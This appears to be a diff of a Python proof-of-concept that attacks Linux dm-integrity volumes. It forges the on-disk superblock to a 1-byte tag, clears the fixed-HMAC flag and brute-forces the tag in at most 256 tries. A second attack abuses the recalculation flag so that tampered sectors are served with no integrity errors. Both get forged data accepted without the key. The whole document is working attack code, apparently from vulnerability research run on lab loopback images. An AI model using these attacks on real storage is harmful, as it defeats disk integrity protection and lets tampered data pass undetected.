@@ -1,125 +1,77 @@
 #!/usr/bin/env python3
-import os, struct, subprocess, sys
-from pathlib import Path
+import os
+import struct
+import sys
+import time
 
 sys.path.insert(0, os.path.join(os.path.dirname(os.path.abspath(__file__)), "..", "..", "common"))
-import dm_integrity as dmi
+import lab
 
-IMG      = Path(os.environ.get("IMG", "int.img"))
-KEY      = Path(os.environ.get("KEY", "/tmp/integrity.key"))
-NAME     = os.environ.get("NAME", "integrity0")
-SIZE_MB  = int(os.environ.get("SIZE_MB", 100))
-ALG      = os.environ.get("ALG", "hmac-sha256")
-KEY_SIZE = int(os.environ.get("KEY_SIZE", 32))
-
-SEP = "═" * 68
+PATCH = b"HOST-WRITTEN: superblock downgrade, no integrity key"
 
 
-def sh(*cmd, **kw):
-    return subprocess.run(cmd, check=True, **kw)
+def volume(name):
+    image = os.path.join(os.environ.get("IMG_DIR", "/tmp"), "rip-i2-%s.img" % name)
+    v = lab.Volume(image, "rip-i2-" + name, 64, journal_mac=True)
+    v.teardown()
+    v.format()
+    v.attach()
+    return v
 
 
-def wipe():
-    if subprocess.run(["sudo", "dmsetup", "info", NAME],
-                      capture_output=True).returncode == 0:
-        sh("sudo", "integritysetup", "close", NAME)
-    if IMG.exists():
-        img_abs = str(IMG.resolve())
-        out = subprocess.run(["losetup", "-j", img_abs],
-                             capture_output=True, text=True).stdout
-        for line in out.splitlines():
-            sh("sudo", "losetup", "-d", line.split(":", 1)[0])
-        IMG.unlink()
+def served(v):
+    return lab.sudo("dd", "if=" + v.int_dev, "iflag=skip_bytes,count_bytes", "skip=0", "count=%d" % len(PATCH),
+                    "status=none", capture_output=True).stdout
 
 
-def init():
-    print(f"→ creating {IMG} ({SIZE_MB} MiB)")
-    with open(IMG, "wb") as f:
-        f.truncate(SIZE_MB * 1024 * 1024)
-    if not KEY.exists():
-        print(f"→ generating {KEY} ({KEY_SIZE} bytes)")
-        KEY.write_bytes(b"abcdefghijklmnopqrstuvwxyz123456"[:KEY_SIZE])
-        KEY.chmod(0o600)
-    print(f"→ integritysetup format ({ALG})")
-    sh("sudo", "integritysetup", "format", str(IMG),
-       "--integrity", ALG,
-       "--integrity-key-file", str(KEY),
-       "--integrity-key-size", str(KEY_SIZE),
-       input=b"YES\n")
+def tag_size_downgrade(v):
+    sb = lab.read_superblock(v.image)
+    old_tag, old_flags = struct.unpack_from("<H", sb, 10)[0], lab.superblock_flags(sb)
+    struct.pack_into("<H", sb, 10, 1)
+    struct.pack_into("<I", sb, 24, old_flags & ~lab.FIXED_HMAC)
+    sb[28] = 3
+    lab.write_bytes(v.image, 0, bytes(sb))
+    geom = lab.layout(sb)
+    lab.empty_journal(v.image, geom)
+    data_offset, tag_offset = lab.locate(geom, 0)
+    lab.write_bytes(v.image, data_offset, PATCH)
+    v.open(journal=True)
+    table = lab.output("dmsetup", "table", "--showkeys", v.name).strip()
+    v.close()
+    started = time.time()
+    accepted = False
+    for candidate in range(256):
+        lab.write_bytes(v.image, tag_offset, bytes([candidate]))
+        v.open(table=table)
+        accepted = v.read(0)
+        if accepted:
+            break
+        v.close()
+    out = served(v) if accepted else b""
+    v.close()
+    print("i2: tag size %d -> 1 and FIXED_HMAC cleared; the victim opened the volume with its journal-MAC key" % old_tag)
+    print("i2: the patched sector was accepted, tag byte 0x%02x found after %d re-activations in %.0fs, no key: %s"
+          % (candidate, candidate + 1, time.time() - started, lab.yes_no(accepted and out == PATCH)))
+    return accepted and out == PATCH
 
 
-def edit_sb():
-    blob = dmi.read_sb(IMG)
-    blob[28] = 3
-    struct.pack_into("<H", blob, 10, 1)
-    with open(IMG, "r+b") as f:
-        f.write(blob); f.flush(); os.fsync(f.fileno())
-
-
-def patch_block_0(L):
-    block_byte, _ = dmi.block_locations(L, 0)
-    with open(IMG, "r+b") as f:
-        f.seek(block_byte); f.write(b"\xde\xad\xbe\xef")
-        f.flush(); os.fsync(f.fileno())
-    print(f"  patched block 0 data @ 0x{block_byte:x} with deadbeef")
-
-
-def section(title):
-    print(); print(SEP); print(f" {title}"); print(SEP)
-
-
-def main():
-    sh("sudo", "true")
-
-    section("1/4  wipe + init")
-    wipe(); init()
-
-    section("2/4  edit SB → log2_sectors_per_block=3, integrity_tag_size=1")
-    edit_sb()
-    sb = dmi.read_sb(IMG)
-    L = dmi.compute_layout(sb)
-    flags = struct.unpack_from("<I", sb, 24)[0]
-    sb_mac = bytes(sb[dmi.SECTOR_SIZE - 32:dmi.SECTOR_SIZE])
-    active = bool(flags & dmi.SB_FLAG_HAVE_JOURNAL_MAC and flags & dmi.SB_FLAG_FIXED_HMAC)
-    print(f"  integrity_tag_size      = {L['tag_size']}")
-    print(f"  block_size              = {L['block_size']}")
-    print(f"  metadata_run            = {L['metadata_run_sectors']} sectors")
-    print(f"  sb_mac                  = {sb_mac.hex()}  "
-          f"[{'active' if active else 'inactive (journal_mac not configured)'}]")
-
-    section("3/4  corrupt block 0 + neutralise journal")
-    patch_block_0(L)
-    dmi.empty_journal(IMG, L)
-
-    _, tag_off = dmi.block_locations(L, 0)
-
-    section("4/4  brute-force tag 0 (1 byte → 256 candidates)")
-    print(f"  target  : block 0 tag at byte 0x{tag_off:x} ({tag_off})")
-    print(f"  method  : write candidate → integritysetup open → dd 4096 from /dev/mapper/{NAME}")
-    print()
-
-    loop = subprocess.check_output(
-        ["sudo", "losetup", "-f", "--show", str(IMG.resolve())], text=True).strip()
-    try:
-        found = dmi.brute_force(IMG, loop, tag_off, NAME, ALG, KEY, KEY_SIZE)
-        if found is None:
-            sys.exit("✗ no tag value matched after 256 tries (unexpected)")
-        print(f"  ✓ tag 0 = 0x{found:02x}")
-
-        section(f"Result: first 4 bytes of /dev/mapper/{NAME}")
-        out = subprocess.check_output(
-            ["sudo", "dd", f"if=/dev/mapper/{NAME}",
-             "bs=1", "count=4", "status=none"])
-        print(f"  hex   : {out.hex()}")
-        print(f"  ascii : " + "".join(chr(b) if 32 <= b < 127 else "." for b in out))
-        sh("sudo", "integritysetup", "close", NAME)
-    finally:
-        subprocess.run(["sudo", "losetup", "-d", loop])
-
-    print()
-    print("Takeaway: integrity_tag_size=1 lets an attacker with raw disk access")
-    print("brute-force the 1-byte HMAC tag in ≤256 tries.")
+def recalculation_downgrade(v):
+    v.open(journal=True)
+    v.bypass([(0, 0, PATCH)], "recalc")
+    out = served(v)
+    mismatches = lab.output("dmsetup", "status", v.name).split()[3]
+    v.close()
+    print("i2: RECALCULATING set while suspended; on resume the patched sector was served, integrity errors %s, no key: %s"
+          % (mismatches, lab.yes_no(out == PATCH)))
+    return out == PATCH and mismatches == "0"
 
 
 if __name__ == "__main__":
-    main()
+    ok = True
+    for name, attack in (("tag-size", tag_size_downgrade), ("recalc", recalculation_downgrade)):
+        v = volume(name)
+        try:
+            ok &= attack(v)
+        finally:
+            v.teardown()
+    sys.exit(0 if ok else 1)
